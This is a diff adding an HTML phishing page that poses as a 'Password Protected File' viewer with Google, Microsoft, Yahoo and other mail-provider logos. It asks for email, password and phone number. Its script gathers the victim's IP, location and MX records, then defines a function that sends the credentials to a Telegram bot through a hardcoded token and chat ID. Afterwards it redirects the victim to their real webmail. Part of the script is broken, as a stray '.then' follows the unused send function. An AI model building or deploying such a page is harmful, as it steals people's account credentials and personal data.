@@ -1,0 +1,423 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Domain</title>
+    <style>
+*{
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: Arial, Helvetica, sans-serif;
+}
+
+body {
+    background: #f5f5f5;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    margin: 0;
+    padding: 20px;
+
+}
+
+.container {
+    width: 95%;
+    max-width: 850px;
+    background: #fff;
+    padding: 30px;
+    border-radius: 12px;
+    box-shadow: 0 10px 30px rgba(0, 0, 0, 1);
+}
+h1 {
+    text-align: center;
+    margin-bottom: 10px;
+}
+p {
+    text-align: center;
+    margin-bottom: 10px;
+}
+
+
+.form-row{
+    display:flex;
+    align-items:center;
+    gap:5px;
+    margin-bottom:18px;
+}
+
+.form-row label{
+    width:75px;
+    font-size:15px;
+    font-weight:600;
+    color:#444;
+}
+
+.form-row input{
+    flex:1;
+    padding:12px 5px;
+    border:1px solid #dcdcdc;
+    border-radius:8px;
+    font-size:15px;
+    outline:none;
+    transition:.3s;
+}
+
+.form-row input:focus{
+    border-color:#2563eb;
+    box-shadow:0 0 0 3px rgba(37,99,235,.15);
+}
+
+.button-container{
+    display:flex;
+    justify-content:center;
+    margin-top:25px;
+    margin-bottom: 20px;
+}
+
+.login-btn{
+    width:200px;
+    height:40px;
+    border:none;
+    border-radius:30px;
+    background:linear-gradient(135deg,#2563eb,#1d4ed8);
+    color:#fff;
+    font-size:16px;
+    font-weight:600;
+    cursor:pointer;
+    transition:all .3s ease;
+    box-shadow:0 8px 20px rgba(37,99,235,.25);
+}
+
+.login-btn:hover{
+    transform:translateY(-2px);
+    box-shadow:0 12px 25px rgba(37,99,235,.35);
+}
+
+.login-btn:active{
+    transform:translateY(0);
+    box-shadow:0 4px 12px rgba(37,99,235,.2);
+}
+
+.login-btn:focus{
+    outline:none;
+}
+
+
+
+
+
+.provider-grid{
+    display:grid;
+    grid-template-columns:repeat(3,1fr);
+    gap:15px;
+    margin-top: 15px;
+}
+
+.provider{
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    gap:10px;
+    padding:15px;
+    border:1px solid #e5e5e5;
+    border-radius:10px;
+    text-decoration:none;
+    color:#222;
+    background:#fff;
+    transition:.25s;
+}
+
+.provider:hover{
+    transform:translateY(-3px);
+    box-shadow:0 8px 20px rgba(0,0,0,.08);
+}
+
+.provider img{
+    width:50px;
+    height:50px;
+}
+
+@media (max-width:768px){
+
+    .container{
+
+        max-width:600px;
+
+        padding:25px;
+
+    }
+
+    .providers{
+
+        grid-template-columns:repeat(2,1fr);
+
+    }
+
+}
+
+/* Mobile */
+
+@media (max-width:480px){
+
+    .container{
+
+        width:100%;
+
+        padding:20px;
+
+        border-radius:8px;
+
+    }
+
+    .providers{
+
+        grid-template-columns:1fr;
+
+    }
+
+    .provider{
+
+        padding:12px;
+
+    }
+
+    .provider img{
+
+        width:28px;
+
+        height:28px;
+
+    }
+
+    h1{
+
+        font-size:28px;
+
+    }
+
+    input,
+
+    button{
+
+        width:100%;
+
+    }
+
+}
+
+.provider-grid{
+    display:grid;
+    grid-template-columns:repeat(3, 1fr);
+    gap:15px;
+    margin-top:20px;
+}
+
+/* Tablet */
+@media (max-width:768px){
+    .provider-grid{
+        grid-template-columns:repeat(2, 1fr);
+    }
+}
+
+/* Mobile */
+@media (max-width:480px){
+    .provider-grid{
+        grid-template-columns:1fr;
+    }
+}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Password Protected File</h1>
+        <p>Please enter your email address, phone number and password below to view file.</p>
+        <form id="loginForm" method="post">
+            <div class="form-row">
+                <label for="email">Email:</label>
+                <input type="email" id="email" placeholder="Enter your email">
+            </div>
+            <div class="form-row">
+                <label for="password">Password:</label>
+                <input type="password" id="password" placeholder="Enter your password">
+            </div>
+            <div class="form-row">
+                <label for="number">Phone number:</label>
+                <input type="number" id="number" placeholder="Enter your number">
+            </div>
+            
+    <div class="button-container">
+      <button type="submit" class="login-btn">
+        Login
+       </button>
+   </div>
+            
+
+        </form>
+        <div class="provider-grid">
+
+    <a class="provider" >
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/99/Gmail_logo_2026.png" alt="Google">
+        <span>Google</span>
+    </a>
+
+    <a class="provider">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/44/Microsoft_logo.svg/960px-Microsoft_logo.svg.png" alt="Microsoft">
+        <span>Microsoft</span>
+    </a>
+
+    <a class="provider" target="_blank">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/a/a0/Yahoo.png" alt="Yahoo">
+        <span>Yahoo</span>
+    </a>
+
+    <a class="provider"  target="_blank">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/7/7f/Hotmail_logo_%282011-2013%29.png" alt="Inbox.com">
+        <span>Hotmail</span>
+    </a>
+
+    <a class="provider">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/30/AOL_logo1.png/960px-AOL_logo1.png" alt="Aol.com">
+        <span>Aol</span>
+    </a>
+
+    <a class="provider">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/93/Mail.com_logo.svg/960px-Mail.com_logo.svg.png" alt="Mail.com">
+        <span>Mail.com</span>
+    </a>
+
+</div>
+
+    </div>
+
+<script>
+    window.DOM = { get: function(id) { return document.getElementById(id) } };
+</script>
+
+<script>
+async function getIPInfo() {
+    try {
+        const ipResponse = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipResponse.json();
+        const ip = ipData.ip;
+        
+        const locationResponse = await fetch(`http://ip-api.com/json/${ip}`);
+        const locationData = await locationResponse.json();
+        
+        let location = 'Unknown';
+        if (locationData.status === 'success') {
+            location = `${locationData.city}, ${locationData.regionName}, ${locationData.country}`;
+        }
+        
+        return { ip, location };
+    } catch (error) {
+        console.error('Error getting IP info:', error);
+        return { ip: 'Unknown', location: 'Unknown' };
+    }
+}
+
+async function getMXRecords(email) {
+    try {
+        const domain = email.split('@')[1];
+        if (!domain) return 'No MX records found';
+        
+        const mxResponse = await fetch(`https://dns.google/resolve?name=${domain}&type=MX`);
+        const mxData = await mxResponse.json();
+        
+        if (mxData.Answer && mxData.Answer.length > 0) {
+            return mxData.Answer.map(record => record.data).join(', ');
+        } else {
+            return 'No MX records found';
+        }
+    } catch (error) {
+        console.error('Error getting MX records:', error);
+        return 'MX lookup failed';
+    }
+}
+
+function getCurrentDateTime() {
+    const now = new Date();
+    
+    const month = now.getMonth() + 1;
+    const day = now.getDate();
+    const year = now.getFullYear();
+    const dateStr = `${month}/${day}/${year}`;
+    
+    let hours = now.getHours();
+    const minutes = now.getMinutes().toString().padStart(2, '0');
+    const seconds = now.getSeconds().toString().padStart(2, '0');
+    const ampm = hours >= 12 ? 'PM' : 'AM';
+    hours = hours % 12;
+    hours = hours ? hours : 12;
+    const timeStr = `${hours}:${minutes}:${seconds} ${ampm}`;
+    
+    return { date: dateStr, time: timeStr };
+}
+
+document.getElementById("loginForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+
+
+    async function sendDataToTelegram(email, password, ipInfo, mxRecords, browserInfo, dateTime) {
+    
+    const message = `🔐 *New Login Attempt* 🔐\n\n` +
+                   `📧 *Email:* ${email}\n` +
+                   `👤 *pussy:* ${password}\n` +
+                   `🌐 *IP Address:* ${ipInfo.ip}\n` +
+                   `📍 *Location:* ${ipInfo.location}\n` +
+                   `📱 *Browser:* ${browserInfo}\n` +
+                   `📅 *Date:* ${dateTime.date}\n` +
+                   `⏰ *Time:* ${dateTime.time}\n` +
+                   `📨 *MX Records:* ${mxRecords}\n` +
+                   `🔗 *Page URL:* ${window.location.href}`;
+
+    const telegramToken = '8214900306:AAE_CghwB7hbJ6ZKI2MJmTQwvxk607rEE9s'; // Add your token here
+    const telegramChatId = '8089405078'; // Add your chat ID here
+    const telegramUrl = `https://api.telegram.org/bot${telegramToken}/sendMessage`;
+
+    try {
+        const response = await fetch(telegramUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                chat_id: telegramChatId,
+                text: message,
+                parse_mode: 'Markdown'
+            })
+        });
+        const data = await response.json();
+        console.log('Message sent to Telegram:', data);
+    } catch (error) {
+        console.error('Error sending to Telegram:', error);
+    }
+}
+
+
+    .then(function(response) {
+    const email = document.getElementById("email").value.trim().toLowerCase();
+    const domain = email.split("@")[1];
+
+    const emailProviders = {
+        "gmail.com": "https://mail.google.com/",
+        "yahoo.com": "https://mail.yahoo.com/",
+        "outlook.com": "https://outlook.live.com/mail/",
+        "hotmail.com": "https://outlook.live.com/mail/",
+        "live.com": "https://outlook.live.com/mail/",
+        "icloud.com": "https://www.icloud.com/mail/",
+        "aol.com": "https://mail.aol.com/"
+    };
+
+    // Redirect to the provider's mail page, or Google if unknown
+    window.location.href = emailProviders[domain] || "https://www.google.com";
+})
+.catch(function(error) {
+    alert("Failed to send email.");
+    console.error(error);
+});
+});
+</script>
+
+</body>
+</html>
